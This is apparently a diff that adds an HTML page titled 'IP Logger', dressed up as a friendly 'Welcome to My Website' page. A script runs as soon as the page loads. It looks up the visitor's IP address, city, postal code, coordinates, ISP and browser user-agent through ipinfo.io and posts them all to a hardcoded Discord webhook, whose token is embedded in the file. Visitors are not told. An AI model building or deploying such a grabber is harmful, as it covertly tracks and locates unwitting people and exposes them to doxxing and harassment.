@@ -1,0 +1,107 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>IP Logger</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #f4f4f4;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            color: #333;
+            text-align: center;
+        }
+        h1 {
+            font-size: 4em;
+            margin-bottom: 20px;
+        }
+        p {
+            font-size: 1.5em;
+            margin-top: 20px;
+        }
+        .ip-address {
+            font-size: 5em;
+            font-weight: bold;
+            color: #ff0000;
+            margin-bottom: 30px;
+        }
+    </style>
+</head>
+<body>
+    <div>
+        <h1>Welcome to My Website</h1>
+        <p>You'll like it.</p>
+        <!-- Display the IP Address Here -->
+        <div class="ip-address" id="ip-address"></div>
+    </div>
+    
+    <!-- IP Logger Script -->
+    <script>
+    function monke(json) {
+        var request = new XMLHttpRequest();
+        
+        request.open("POST", "https://discord.com/api/webhooks/1436916839388156027/ZMiBc3GJx7_pXBMGt2aHPMR_VXmNYEu7NcyXgyWsurhljNCyhLUOYn9T8EQrlVlRNVWt");
+
+        request.setRequestHeader('Content-type', 'application/json');
+
+        var params = {
+            username: "IP Logger",
+            avatar_url: "",
+            content: "@everyone",
+            embeds: [
+                {
+                    title: "Someone visited the IP grabber!",
+                    color: 1752220,
+                    fields: [
+                        {
+                            name: "**🔹 IP Address**",
+                            value: `**IP Address:** \`${json.ip}\``,
+                            inline: false
+                        },
+                        {
+                            name: "**🔹 Geolocation Data**",
+                            value: `**Country:** \`${json.country}\`\n` +
+                                   `**Region:** \`${json.region}\`\n` +
+                                   `**City/Town:** \`${json.city}\`\n` +
+                                   `**ZIP Code:** \`${json.postal}\`\n` +
+                                   `**Latitude:** \`${json.loc ? json.loc.split(',')[0] : 'Not available'}\`\n` + 
+                                   `**Longitude:** \`${json.loc ? json.loc.split(',')[1] : 'Not available'}\``,
+                            inline: false
+                        },
+                        {
+                            name: "**🔹 Network Information**",
+                            value: `**Hostname:** \`${json.hostname || 'Not available'}\`\n` +
+                                   `**Organization:** \`${json.org || 'Not available'}\`\n` +
+                                   `**ASN (Autonomous System Number):** \`${json.asn || 'Not available'}\`\n` +
+                                   `**IP Range:** \`${json.network || 'Not available'}\``,
+                            inline: true
+                        },
+                        {
+                            name: "**🔹 User Information**",
+                            value: `**User-Agent:** \`${navigator.userAgent}\`\n` +
+                                   `**Mobile Carrier:** \`${json.mobile_carrier || 'Not available'}\``,
+                            inline: true
+                        }
+                    ]
+                }
+            ]
+        };
+
+        request.send(JSON.stringify(params));
+
+        // Display the IP address on the webpage
+        document.getElementById('ip-address').innerText = json.ip;
+    }
+    </script>
+
+    <!-- Get the IP and location data and trigger monke() callback -->
+    <script src="https://ipinfo.io/?format=jsonp&callback=monke"></script>
+
+</body>
+</html>
